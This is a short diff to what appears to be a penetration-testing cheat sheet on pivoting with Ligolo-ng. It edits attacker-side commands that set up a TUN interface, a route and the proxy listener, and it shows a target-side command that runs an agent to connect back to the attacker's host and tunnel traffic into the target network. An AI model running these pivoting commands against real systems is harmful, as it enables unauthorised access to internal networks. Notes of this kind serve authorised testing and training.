@@ -55,9 +55,13 @@ Ligolo-ng — TUN interface based pivot (fast, supports all protocols).
 
 ```bash
 # Attacker — start proxy
-sudo ip tuntap add user $USER mode tun ligolo
+sudo ip tuntap add user $USER(kali) mode tun ligolo
 sudo ip link set ligolo up
+sudo ip route add RHOST or LOCALHOST or /24 dev ligolo
+
 ./proxy -selfcert -laddr 0.0.0.0:11601
+OR
+sudo ./proxy -selfcert
 
 # TARGET — connect back
 .\agent.exe -connect LHOST:11601 -ignore-cert
